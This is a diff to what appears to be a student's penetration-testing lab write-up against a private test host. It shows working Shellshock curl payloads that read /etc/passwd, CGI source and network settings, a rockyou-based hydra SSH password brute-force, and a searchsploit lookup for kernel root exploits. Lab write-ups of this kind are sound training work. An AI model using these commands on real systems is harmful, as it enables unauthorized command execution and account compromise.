@@ -22,7 +22,28 @@
 - I used the command ```curl -H 'User-Agent: () { :; }; echo ; echo ; /bin/cat /etc/passwd' bash -s :'' http://10.0.5.23/cgi-bin/status```
   - That command execute a chosen command, by exploiting the webserver. The command uses the ```cat``` command to output the contents of the /etc/passwd file
 - I also used this command: ```curl -H 'User-Agent: () { :; }; echo ; echo ; /bin/cat status' bash -s :'' http://10.0.5.23/cgi-bin/status```
-  - The command uses curl to navigate the files of 10.0.5.23 to use execute a chosen command, by exploiting the webserver. The command uses the ```cat``` command to output the code behind the status cgi
+  - The command uses curl to navigate the files of 10.0.5.23 to execute a chosen command, by exploiting the webserver. The command uses the ```cat``` command to output the code behind the status cgi
+- A third command that I used is ```curl -H 'User-Agent: () { :; }; echo ; echo ; /sbin/ifconfig' bash -s :'' http://10.0.5.23/cgi-bin/status``` 
+  - That command uses curl to execute a chosen command remotely, by exploiting the webserver. The command uses the ```ifconfig``` command to output the network information of the exploited host.
+
+## Making a Password List
+- I used the /usr/share/wordlists/rockyou.txt.gz file to help create a list of potential passwords for the samwise user.
+- I first extracted the rockyou.txt.gz file using ```sudo gzip -d /usr/share/wordlists/rockyou.txt.gz```
+- I then used the command ``` cat /usr/share/wordlists/rockyou.txt | grep -i "samwise" > passwordlist.txt``` to gather a list of possible passwords for the samwise user.
+- I then used the command ```hydra -l samwise -P passwordlist.txt 10.0.5.23 -t 4 ssh``` to determine the password for the samwise user, using passwordlist.txt
+- Before testing out the ssh, I had to create and edit the ~/.ssh/config file by adding the lines:
+```
+HostkeyAlgorithms +ssh-rsa
+PubkeyAcceptedAlgorithms +ssh-rsa
+```
+  - This allowed me to ssh to 10.0.5.23
+
+- I was then able to ssh into 10.0.5.23 using the samwise user and the password.
+
+## Root Compromise
+- I searched for known exploits on the Linux Kernel version of the target host using the command ```searchsploit Linux Kernel 2.6```. The command provided a list of known exploits for the linux kernel version.
+
+
 
 
 
